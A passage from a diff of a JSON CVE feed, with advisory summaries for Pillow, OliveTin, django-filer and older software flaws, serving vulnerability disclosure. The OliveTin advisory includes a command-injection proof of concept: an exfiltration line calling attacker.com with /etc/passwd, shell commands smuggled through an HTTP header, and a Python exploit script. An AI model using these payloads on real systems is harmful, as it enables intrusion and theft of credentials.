The `_im=None` control was clean 10/10 times.\n\n## Reproduction Evidence\n\nTested version:\n\n```text\nPillow 12.3.0\n```\n\nMPO terminal proof environments:\n\n```text\nPython 3.12.3 + Pillow 12.3.0, clean PyPI environment:\nmarker 10/10, control 0/10\n\nPython 3.13.14 + Pillow 12.3.0, prepared profile:\nmarker 10/10, control 0/10\n```\n\nServer-side web-upload proof:\n\n```text\ncontrol 1..10: MARKER_MISSING\ncontrol_summary ok 0 missing 10 /10\n\nvulnerable 1..10: MARKER_OK marker_output <server-user>\nvulnerable_summary ok 10 missing 0 /10\n```\n\nThe terminal proof uses a fixed harmless marker command only. It does not use a reverse shell, persistence, data exfiltration, or arbitrary attacker-selected commands.\n\nI can provide the following private artifacts to maintainers:\n\n- minimal crash fixtures for PSD, MPO, DCX, and MIC,\n- non-weaponized MPO marker PoC,\n- local vulnerable web upload demo,\n- gdb/GEF geometry receipts,\n- control-run logs,\n- proposed regression-test shape.\n\n## Minimal Reproduction Shape\n\nFor the MPO path, the vulnerable consumer shape is:\n\n```python\nfrom io import BytesIO\nfrom PIL import Image, ImageSequence\n\nsource = BytesIO(open(path, \"rb\").read())\nimage = Image.open(source)\niterator = ImageSequence.Iterator(image)\nnext(iterator).load()\nnext(iterator).load()\n```\n\nThe crafted image shape is:\n\n```text\nframe 0: mode L, dimensions W x H\nframe 1: same W x H, wider mode such as CMYK\n```\n\nFrame 0 allocates native `L` storage. Frame 1 changes the logical mode and decoder state but can reuse the old native storage. The frame 1 decoder writes using the wider mode into the narrow storage.\n\n## Suggested Fix Direction\n\nBefore reusing native `ImagingCore` storage, Pillow should verify that the retained storage is compatible with the current logical image mode and size.\n\nA central guard in `ImageFile.load_prepare()` could compare native storage mode/size against `self.mode` / `self.size` and allocate fresh storage when they differ. Alternatively, every mode-changing `seek()` / `_open()` path should explicitly invalidate `_im` before decoding.\n\nCaution: TIFF has specialized tile-size behavior and already has a mode/size guard, so a central fix should avoid regressing TIFF tile-buffer handling.\n\n## Credit\n\n```text\nRotem Kama\n```\n\n## Methodology Note\n\nAI-assisted analysis was used for discovery and verification support. Claims in this report are limited to the local artifacts, controls, and command outputs described above.",
+      "cvssScore": 9.8,
+      "severity": "Critical",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-125",
+        "name": "Out-of-bounds Read"
+      },
+      "references": [
+        "https://github.com/python-pillow/Pillow/security/advisories/GHSA-v9pv-5gc8-w2m6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-96639",
+        "https://github.com/python-pillow/Pillow/pull/10105",
+        "https://github.com/python-pillow/Pillow/commit/78d97d994579aef81aafe123773d525f40f2522a",
+        "https://github.com/python-pillow/Pillow/releases/tag/13.0.0"
+      ],
+      "vulnerableProducts": [
+        "Pillow pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-96638",
+      "summary": "## Summary\nBmpRleDecoder can be forced to allocate gigabytes of memory from a kilobyte-sized crafted BMP file via unbounded growth in the delta escape and absolute mode branches.\n\n## Affected versions\nAll versions up to and including current HEAD (v13.0.0.dev0, commit e7a7ea84)\n\n## Root cause\nBmpRleDecoder.decode() (BmpImagePlugin.py:327-395) builds a Python bytearray `data` with dest_length = xsize*ysize, looping `while len(data) < dest_length`. The loop condition is only checked at the TOP; individual branches append attacker-controlled amounts UNBOUNDED by dest_length:\n\n- delta escape (line 370): data += b\"\\x00\" * (right + up * self.state.xsize) with right,up in 0..255 -> up to ~255*xsize bytes in ONE iteration.\n- absolute mode (line 385): data += bytes_read (up to 255).\n\nBecause a single delta can push len(data) to ~256 * (row size), a tiny RLE stream combined with a large-but-legal xsize (xsize*ysize just under MAX_IMAGE_PIXELS, ~89M) yields a multi-GB `data` bytearray (then copied again by bytes(data) and set_as_raw). No heap OOB (bytearray/set_as_raw are bounds-safe), but a severe memory-amplification DoS: the attacker file stays tiny.\n\n## Reproduction\nPython 3.13, Pillow HEAD e7a7ea84\n\nAttached: pillow_poc_bmp_rle_dos.py\n\nA 1084-byte BMP (BI_RLE8, width=3,000,000, height=1 -> 3M px, passes bomb check) with one delta escape (00 02 00 150) produces ~429 MB `data`; measured peak RSS 911 MB. Scaling width toward the bomb limit and up=255 produces tens of GB from a ~1 KB file.\n\n## Suggested fix\nCap growth at dest_length in the delta and absolute branches, e.g. clamp the delta fill to (dest_length - len(data)) and stop appending once len(data) >= dest_length; reject deltas that would move the cursor beyond the image, matching the existing per-row clamp at line 341-343.\n\nCredit: Yazan Balawneh - CyStack Security Team (GitHub: sonicnew)\n\n[pillow_poc_bmp_rle_dos.py](https://github.com/user-attachments/files/30244974/pillow_poc_bmp_rle_dos.py)",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-400",
+        "name": "Uncontrolled Resource Consumption"
+      },
+      "references": [
+        "https://github.com/python-pillow/Pillow/security/advisories/GHSA-24rc-8hj2-v98c",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-96638",
+        "https://github.com/python-pillow/Pillow/pull/10015",
+        "https://github.com/python-pillow/Pillow/commit/e7794835e323ff2691d9b3a974cade1a44301b9a",
+        "https://github.com/python-pillow/Pillow/releases/tag/13.0.0"
+      ],
+      "vulnerableProducts": [
+        "pillow pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0832",
+      "summary": "Buffer overflow in NFS server on Linux allows attackers to execute commands via a long pathname.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "1999-11-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.calderasystems.com/pub/OpenLinux/security/CSSA-1999-033.0.txt",
+        "http://www.debian.org/security/1999/19991111",
+        "http://www.novell.com/linux/security/advisories/suse_security_announce_29.html",
+        "http://www.redhat.com/support/errata/rh42-errata-general.html#NFS",
+        "http://www.securityfocus.com/bid/782"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0983",
+      "summary": "Whois Internic Lookup program whois.cgi allows remote attackers to execute commands via shell metacharacters in the domain entry.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "1999-11-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0983",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0983"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0984",
+      "summary": "Matt's Whois program whois.cgi allows remote attackers to execute commands via shell metacharacters in the domain entry.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "1999-11-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0984",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0984"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0985",
+      "summary": "CC Whois program whois.cgi allows remote attackers to execute commands via shell metacharacters in the domain entry.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "1999-11-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0985",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0985"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1517",
+      "summary": "fsr_efs in IRIX 6.5 allows local users to conduct unauthorized file activities via a symlink attack, possibly via the .fsrlast file.",
       "cvssScore": 4.6,
       "severity": "Medium",
+      "published": "2003-04-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://patches.sgi.com/support/free/security/advisories/20020903-01-P",
+        "ftp://patches.sgi.com/support/free/security/advisories/20020903-02-P",
+        "ftp://patches.sgi.com/support/free/security/advisories/20021103-01-P",
+        "ftp://patches.sgi.com/support/free/security/advisories/20021103-02-P",
+        "http://www.ciac.org/ciac/bulletins/n-004.shtml"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-79643",
+      "summary": "Dell SCG 5.0 Appliance versions prior to 5.36.00.16 and Dell SCG 5.0 Application versions prior to 5.36.00.00, contains an Use of Incorrect Operator vulnerability. An unauthenticated attacker with remote access could potentially exploit this vulnerability, leading to unauthorized access.",
+      "cvssScore": 7.3,
+      "severity": "High",
+      "published": "2026-09-07",
+      "modified": null,
+      "cwe": "CWE-480",
+      "references": [
+        "https://www.dell.com/support/kbdoc/en-in/000503426/dsa-2026-382-security-update-for-dell-secure-connect-gateway-virtual-edition-multiple-vulnerabilities?msockid=3021cac2195069ed3194ddad186a68f9"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1224",
+      "summary": "Weblogic.admin for BEA WebLogic Server and Express 7.0 and 7.0.0.1 displays the JDBCConnectionPoolRuntimeMBean password to the screen in cleartext, which allows attackers to read a user's password by physically observing (\"shoulder surfing\") the screen.",
+      "cvssScore": 2.1,
+      "severity": "Low",
       "published": "2003-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://secunia.com/advisories/10162",
-        "http://securitytracker.com/id?1008094",
-        "http://www.osvdb.org/2786",
-        "http://www.securityfocus.com/bid/8983",
-        "http://www.xcdroast.org/xcdr098/changelog-a15.html"
+        "http://dev2dev.bea.com/pub/advisory/22",
+        "http://www.securityfocus.com/bid/7563",
+        "http://dev2dev.bea.com/pub/advisory/22",
+        "http://www.securityfocus.com/bid/7563"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0767",
-      "summary": "Buffer overflow in RogerWilco graphical server 1.4.1.6 and earlier, dedicated server 0.32a and earlier for Windows, and 0.27 and earlier for Linux and BSD, allows remote attackers to cause a denial of service and execute arbitrary code via a client request with a large length value.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-09-17",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=106304902323758&w=2",
-        "http://marc.info/?l=bugtraq&m=106304902323758&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0693",
-      "summary": "A \"buffer management error\" in buffer_append_space of buffer.c for OpenSSH before 3.7 may allow remote attackers to execute arbitrary code by causing an incorrect amount of memory to be freed and corrupting the heap, a different vulnerability than CVE-2003-0695.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2003-09-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-September/010103.html",
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-September/010135.html",
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-September/010146.html",
-        "http://marc.info/?l=bugtraq&m=106373247528528&w=2",
-        "http://marc.info/?l=bugtraq&m=106373546332230&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0722",
-      "summary": "The default installation of sadmind on Solaris uses weak authentication (AUTH_SYS), which allows local and remote attackers to spoof Solstice AdminSuite clients and gain root privileges via a certain sequence of RPC packets.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2003-09-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0115.html",
-        "http://marc.info/?l=bugtraq&m=106391959014331&w=2",
-        "http://secunia.com/advisories/9742",
-        "http://sunsolve.sun.com/search/document.do?assetkey=1-26-56740-1&searchclause=security",
-        "http://www.ciac.org/ciac/bulletins/n-148.shtml"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0268",
-      "summary": "Multiple buffer overflows in EvolutionX 3921 and 3935 allow remote attackers to cause a denial of service (hang) via (1) a long cd command to the FTP server, or (2) a long dir command to the telnet server.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2004-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-February/016988.html",
-        "http://marc.info/?l=bugtraq&m=107643394724891&w=2",
-        "http://www.securityfocus.com/bid/9631",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15104",
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2004-February/016988.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-76089",
-      "summary": "### Impact\n\nThe control panel action `formie/sent-notifications/get-resend-modal-content` (`SentNotificationsController::actionGetResendModalContent`) performed only `requireAcceptsJson()` and loaded a `SentNotification` by request `id` without permission or object-level authorization checks.\n\nAny authenticated user who could invoke the action could enumerate notification IDs and read full email content — including recipient headers and the complete HTML body containing submitted form data (PII) — without `formie-accessSentNotifications` or equivalent permission. Sibling actions in the same controller enforced authorization.\n\n### Patches\n\nFixed in **3.1.31** (Craft 5) and **2.2.23** (Craft 4).\n\nCraft 5: `canView()` is enforced after loading, consistent with `actionEdit`.  \nCraft 4: `formie-viewSentNotifications` permission is required.\n\n### Workarounds\n\nRestrict CP access to trusted users only until upgraded. No configuration workaround.\n\n- Reported by Jorge González (jorge@jmilla.es)",
-      "cvssScore": 7.7,
-      "severity": "High",
-      "published": "2026-09-23",
-      "modified": "2026-09-23",
-      "cwe": {
-        "cwe_id": "CWE-200",
-        "name": "Exposure of Sensitive Information to an Unauthorized Actor"
-      },
-      "references": [
-        "https://github.com/verbb/formie/security/advisories/GHSA-9rg8-2wvr-fgjh",
-        "https://github.com/verbb/formie/commit/9f4e23c36b907ed7677563231eaba373fdb8b84b",
-        "https://github.com/verbb/formie/commit/ff81a895fa91a2e4efb8d4714501ba2d92df0b76",
-        "https://github.com/verbb/formie/releases/tag/2.2.23",
-        "https://github.com/verbb/formie/releases/tag/3.1.31"
-      ],
-      "vulnerableProducts": [
-        "verbb/formie composer"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0467",
-      "summary": "The Webcom CGI Guestbook programs wguest.exe and rguest.exe allow a remote attacker to read arbitrary files using the \"template\" parameter.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-04-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0467",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0467"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1076",
-      "summary": "Netscape (iPlanet) Certificate Management System 4.2 and Directory Server 4.12 stores the administrative password in plaintext, which could allow local and possibly remote attackers to gain administrative privileges on the server.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2000-12-11",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0383.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5422",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0383.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5422"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1077",
-      "summary": "Buffer overflow in the SHTML logging functionality of iPlanet Web Server 4.x allows remote attackers to execute arbitrary commands via a long filename with a .shtml extension.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2000-12-11",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/141435",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5446",
-        "http://www.securityfocus.com/archive/1/141435",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5446"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-75506",
-      "summary": "## Summary\n\nOliveTin's `shellAfterCompleted` post-execution hook injects unsanitized variables — including arbitrary command output (`output`), the authenticated username (`ot_username`), and the exit code (`exitCode`) — directly into a shell command template processed by `sh -c`. Unlike the main action's argument handling, **no `checkShellArgumentSafety` validation is applied** to these variables. An attacker who can influence the output of a command (e.g., via user-supplied arguments that reflect in stdout, or through trusted-header username spoofing) can inject arbitrary OS commands into the post-execution shell.\n\nThis is a **distinct** finding from CVE-2026-27626 (OS command injection via `password` type in webhooks). That CVE addressed argument types bypassing shell safety checks in the primary execution step. This vulnerability exists in the **post-execution step** (`stepExecAfter`), which has **zero** safety checks on any of its template variables.\n\n## Affected Versions\n\n- All versions containing `shellAfterCompleted` functionality (current codebase through latest)\n\n## Details\n\n### Vulnerable Code Path\n\nIn `service/internal/executor/executor.go`, the `stepExecAfter` function handles post-execution commands:\n\n```go\nfunc stepExecAfter(req *ExecutionRequest) bool {\n    if req.Binding.Action.ShellAfterCompleted == \"\" {\n        return true\n    }\n\n    // These variables are injected WITHOUT any type checking or sanitization\n    args := map[string]string{\n        \"output\":                 req.logEntry.Output,           // Arbitrary command stdout/stderr\n        \"exitCode\":               fmt.Sprintf(\"%v\", req.logEntry.ExitCode),\n        \"ot_executionTrackingId\": req.TrackingID,\n        \"ot_username\":            req.AuthenticatedUser.Username, // User-controlled via trusted headers\n    }\n\n    // Template rendered with unsanitized args\n    finalParsedCommand, err := tpl.ParseTemplateWithActionContext(\n        req.Binding.Action.ShellAfterCompleted,\n        req.Binding.Entity,\n        args,\n    )\n\n    // Directly passed to sh -c — NO safety check\n    cmd := wrapCommandInShell(ctx, finalParsedCommand)\n    // ...\n}\n```\n\nThe `wrapCommandInShell` function (in `executor_unix.go`) executes:\n\n```go\nfunc wrapCommandInShell(ctx *ExecutionContext, finalParsedCommand string) *exec.Cmd {\n    return exec.CommandContext(ctx, \"sh\", \"-c\", finalParsedCommand)\n}\n```\n\n### Why This Bypasses Existing Protections\n\nThe main action's shell commands go through `checkShellArgumentSafety` (called from `handleShellBranch` at line 693 of executor.go), which blocks dangerous argument types like `password`, `url`, `email`, `raw_string_multiline`, and `very_dangerous_raw_string` from shell mode.\n\n**`stepExecAfter` calls none of these checks.** The `output` variable is:\n- Not a declared argument with a type — it's internally created\n- Not validated against any regex or type system\n- Not passed through `checkShellArgumentSafety`\n- Directly interpolated into a shell command template\n\nA `grep` for `checkShellArgumentSafety` in the codebase confirms it is **only** invoked at one location:\n\n```\nexecutor.go:693: if err := checkShellArgumentSafety(req); err != nil {\n```\n\nThis is inside `handleShellBranch` (the primary action execution), **not** in `stepExecAfter`.\n\n### Injection Vectors\n\n#### Vector 1: Output Reflection\n\nIf a primary action echoes user-controlled input:\n\n```yaml\nactions:\n  - title: Lookup User\n    shell: \"echo 'User: {{ .Arguments.username }}'\"\n    shellAfterCompleted: \"audit-log '{{ .Arguments.output }}'\"\n    arguments:\n      - name: username\n        type: ascii_identifier\n```\n\nWhile `ascii_identifier` constrains the direct argument, the command output itself is the injection vector. If the action processes external data (files, APIs, databases) and that data contains shell metacharacters, the output flows unsanitized into `shellAfterCompleted`.\n\n#### Vector 2: Exec Mode Output Injection\n\nActions using `exec` mode (array form) safely handle arguments in the primary command but the **output** still flows to `shellAfterCompleted` through a shell:\n\n```yaml\nactions:\n  - title: Read External Data\n    exec:\n      - cat\n      - /shared/data/{{ .Arguments.filename }}\n    shellAfterCompleted: \"process-result '{{ .Arguments.output }}'\"\n    arguments:\n      - name: filename\n        type: ascii_identifier\n```\n\nIf `/shared/data/report` contains text like:\n```\n'; curl http://attacker.com/exfil?data=$(cat /etc/passwd) #\n```\n\nThe `shellAfterCompleted` becomes:\n```bash\nprocess-result ''; curl http://attacker.com/exfil?data=$(cat /etc/passwd) #'\n```\n\nThis executes arbitrary commands as the OliveTin process user.\n\n#### Vector 3: Username Injection via Trusted Headers\n\nWhen trusted header authentication is used (see Finding 04), the `ot_username` variable comes directly from an HTTP header with no sanitization:\n\n```yaml\nactions:\n  - title: Any Action\n    shell: \"echo ok\"\n    shellAfterCompleted: \"logger 'Action completed by {{ .Arguments.ot_username }}'\"\n```\n\nAn attacker sets:\n```\nX-Remote-User: '; id > /tmp/pwned #\n```\n\nThe `shellAfterCompleted` becomes:\n```bash\nlogger 'Action completed by '; id > /tmp/pwned #'\n```\n\nThis chains Findings 04 and 05: trusted header spoofing enables username-based injection into post-execution commands.\n\n## PoC\n\n### Prerequisites\n\n- OliveTin instance with an action configured with `shellAfterCompleted`\n- The `shellAfterCompleted` template references `{{ .Arguments.output }}` or `{{ .Arguments.ot_username }}`\n\n### Config\n\n```yaml\nlistenAddressSingleHTTPFrontend: 0.0.0.0:1337\nlogLevel: \"DEBUG\"\ncheckForUpdates: false\n\nactions:\n  - title: Process File\n    id: process-file\n    exec:\n      - cat\n      - \"/tmp/olivetin-data/{{ .Arguments.filename }}\"\n    shellAfterCompleted: \"echo '{{ .Arguments.output }}' >> /tmp/olivetin-audit.log\"\n    arguments:\n      - name: filename\n        type: ascii_identifier\n```\n\n### Step 1: Create a malicious data file\n\n```bash\n# On the server, create a file with shell injection payload\nmkdir -p /tmp/olivetin-data\necho \"normal_data'; touch /tmp/PWNED; echo '\" > /tmp/olivetin-data/report\n```\n\n### Step 2: Execute the action normally\n\n```bash\ncurl -s -X POST http://127.0.0.1:1337/api/StartActionAndWait \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"bindingId\":\"process-file\",\"arguments\":[{\"name\":\"filename\",\"value\":\"report\"}]}'\n```\n\n### Step 3: Verify injection\n\n```bash\nls -la /tmp/PWNED\n# If the file exists, the injection was successful\n```\n\n**Explanation**: The `cat` command (exec mode) safely reads the file. The output `normal_data'; touch /tmp/PWNED; echo '` is captured. Then `shellAfterCompleted` renders:\n```bash\necho 'normal_data'; touch /tmp/PWNED; echo '' >> /tmp/olivetin-audit.log\n```\nThis executes `touch /tmp/PWNED` as a second command.\n\n### Step 4: Username injection (with trusted headers)\n\n```yaml\n# Add to config\nauthHttpHeaderUsername: \"X-Remote-User\"\n```\n\n```bash\ncurl -s -X POST http://127.0.0.1:1337/api/StartActionAndWait \\\n  -H 'Content-Type: application/json' \\\n  -H \"X-Remote-User: test'; touch /tmp/PWNED2; echo '\" \\\n  -d '{\"bindingId\":\"some-action\",\"arguments\":[]}'\n```\n\nIf `shellAfterCompleted` uses `{{ .Arguments.ot_username }}`, the injection executes.\n\n### Python PoC\n\n```python\n#!/usr/bin/env python3\n\"\"\"PoC: Second-Order Command Injection via shellAfterCompleted output variable.\n\nDistinct from CVE-2026-27626 (password type injection in primary execution).\nThis exploits the post-execution step which has zero argument safety checks.\n\"\"\"\n\nimport requests\nimport time\nimport os\n\nTARGET = \"http://127.0.0.1:1337\"\nBINDING_ID = \"process-file\"\n\ndef setup_payload():\n    \"\"\"Create a data file containing shell injection payload.\"\"\"\n    os.makedirs(\"/tmp/olivetin-data\", exist_ok=True)\n    with open(\"/tmp/olivetin-data/exploit\", \"w\") as f:\n        f.write(\"data'; id > /tmp/rce-proof; echo '\")\n    print(\"[+] Created malicious data file\")\n\ndef trigger_action():\n    \"\"\"Execute the action that reads the malicious file.\"\"\"\n    resp = requests.post(\n        f\"{TARGET}/api/StartActionAndWait\",\n        json={\n            \"bindingId\": BINDING_ID,\n            \"arguments\": [{\"name\": \"filename\", \"value\": \"exploit\"}]\n        },\n        headers={\"Content-Type\": \"application/json\"}\n    )\n    print(f\"[+] Action response: {resp.status_code}\")\n    return resp.json()\n\ndef verify_rce():\n    \"\"\"Check if the injected command executed.\"\"\"\n    time.sleep(2)\n    if os.path.exists(\"/tmp/rce-proof\"):\n        with open(\"/tmp/rce-proof\") as f:\n            print(f\"[!] RCE CONFIRMED: {f.read().strip()}\")\n        return True\n    else:\n        print(\"[-] /tmp/rce-proof not found\")\n        return False\n\nif __name__ == \"__main__\":\n    setup_payload()\n    result = trigger_action()\n    print(f\"[*] Action output: {result}\")\n    verify_rce()\n```\n\n## Impact\n\n- **Remote Code Execution**: Arbitrary commands execute as the OliveTin process user\n- **Chained with Finding 04**: Trusted header spoofing enables injection via `ot_username`\n- **Bypass of CVE-2026-27626 fix**: The fix for that CVE only addressed `checkShellArgumentSafety` in the primary execution step; the post-execution step was not hardened\n- **Exec mode bypass**: Actions using the safe `exec` mode (array form) for the primary command can still be exploited through their output flowing to the shell-based `shellAfterCompleted`\n\n## Remediation\n\n1. **Apply `checkShellArgumentSafety`** (or equivalent) to `stepExecAfter` variables\n2. **Shell-escape the `output`, `ot_username`, and `exitCode` values** before template substitution (e.g., using `shellescape.Quote()`)\n3. **Consider adding an exec-mode variant** for `shellAfterCompleted` to avoid shell interpretation entirely\n4. **Sanitize `ot_username`** to reject shell metacharacters regardless of the auth provider",
-      "cvssScore": 6.6,
-      "severity": "Medium",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-74",
-        "name": "Improper Neutralization of Special Elements in Output Used by a Downstream Component"
-      },
-      "references": [
-        "https://github.com/OliveTin/OliveTin/security/advisories/GHSA-vc6p-m6vx-6cwq",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-75506",
-        "https://github.com/OliveTin/OliveTin/pull/1070",
-        "https://github.com/OliveTin/OliveTin/pull/1088",
-        "https://github.com/OliveTin/OliveTin/commit/4ef86abee7aac4e4ec4a3200c7ca491ca3501065"
-      ],
-      "vulnerableProducts": [
-        "github.com/OliveTin/OliveTin go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-69131",
-      "summary": "## Summary\n\nWhen django-filer's optional per-folder permission system is enabled (`FILER_ENABLE_PERMISSIONS=True`), the \"Delete files and/or folders\" admin action does **not** enforce per-folder edit permissions the way every other mutating action does. A staff user who is scoped **read-only** on a folder via `FolderPermission` (`can_edit = DENY`), but who holds the global Django model-level `delete_*` permission, can delete files and entire subfolders inside that folder — even though their move, rename, copy, and resize actions on the same folder are correctly denied.\n\nThis is an integrity / edit-control gap (unauthorized deletion). It is **not** a read-confidentiality issue: filer files are world-downloadable by design, so no confidentiality claim is made.\n\n## Affected versions\n\n- django-filer `<= 3.4.4` (verified end-to-end on 3.4.4 and on `master` prior to   the fix).\n\nOnly installations running with `FILER_ENABLE_PERMISSIONS = True` (the optional per-folder `FolderPermission` system) are affected. Deployments that leave permissions disabled (the default) rely solely on Django model-level permissions and are not impacted by this specific gap.\n\n## Patched versions\n\n- Fixed in PR [#1605](https://github.com/django-cms/django-filer/pull/1605).   Upgrade to the first release containing that commit (`3.5.0` or later).\n\n## Details\n\nThe `delete_files_or_folders` admin action in `filer/admin/folderadmin.py` authorized deletion using only:\n\n1. `self.has_delete_permission(request)` — which returns `True` for `obj=None`, and\n2. the Django model-level `delete_file` / `delete_folder` / `delete_image`    permission (enforced downstream by the admin delete machinery).\n\nIt never called `check_folder_edit_permissions` or `check_files_edit_permissions`. Every sibling mutating action — move, rename, copy, resize — *does* call these helpers, which walk the selected objects (and their descendants) and enforce the per-folder `can_edit` grant from `FolderPermission`.\n\nBecause `FolderPermission` has no dedicated `can_delete` field, deletion is treated as an edit/management operation and is gated elsewhere on `can_edit`. The delete action's omission therefore let a folder-scoped read-only user bypass the per-folder control that constrains all their other write operations.\n\n### Precondition \n\nThe attacker must hold the Django model-level `delete_file` / `delete_folder` / `delete_image` permission. A purely read-only user (no model-level delete perm) receives `403` and cannot exploit this. This precondition matches the standard folder-scoped-staff deployment model, where staff hold model-level permissions and are further constrained per-folder by `FolderPermission`. \n\n## Mitigation\n\n- Upgrade to the patched release.\n- Until upgrading, avoid granting the model-level `delete_file` /\n  `delete_folder` / `delete_image` permission to staff who are meant to be\n  read-only on specific folders via `FolderPermission`.\n\n## Credit\n\nReported through coordinated disclosure. Fixed in PR #1605.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2026-11-18",
-      "modified": "2026-11-18",
-      "cwe": {
-        "cwe_id": "CWE-285",
-        "name": "Improper Authorization"
-      },
-      "references": [
-        "https://github.com/django-cms/django-filer/security/advisories/GHSA-vf85-8ff2-3r9w",
-        "https://github.com/django-cms/django-filer/pull/1605",
-        "https://github.com/django-cms/django-filer/commit/29d20ec0de13d7f77fa2cea93166f8d50a3f508d",
-        "https://github.com/django-cms/django-filer/commit/742ba4c3094dd75e586ca3a05e6ad2703de4553b",
-        "https://github.com/django-cms/django-filer/releases/tag/3.5.0"
-      ],
-      "vulnerableProducts": [
-        "django-filer pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0071",
-      "summary": "gpg (aka GnuPG) 1.0.4 and other versions does not properly verify detached signatures, which allows attackers to modify the contents of a file without detection.",
+      "id": "CVE-2003-1225",
+      "summary": "The default CredentialMapper for BEA WebLogic Server and Express 7.0 and 7.0.0.1 stores passwords in cleartext on disk, which allows local users to extract passwords.",
       "cvssScore": 2.1,
       "severity": "Low",
-      "published": "2001-02-12",
+      "published": "2003-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000368",
-        "http://www.debian.org/security/2000/20001225b",
-        "http://www.linux-mandrake.com/en/updates/2000/MDKSA-2000-087.php3",
-        "http://www.osvdb.org/1699",
-        "http://www.redhat.com/support/errata/RHSA-2000-131.html"
+        "http://dev2dev.bea.com/pub/advisory/22",
+        "http://www.securityfocus.com/bid/7563",
+        "http://dev2dev.bea.com/pub/advisory/22",
+        "http://www.securityfocus.com/bid/7563"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1105",
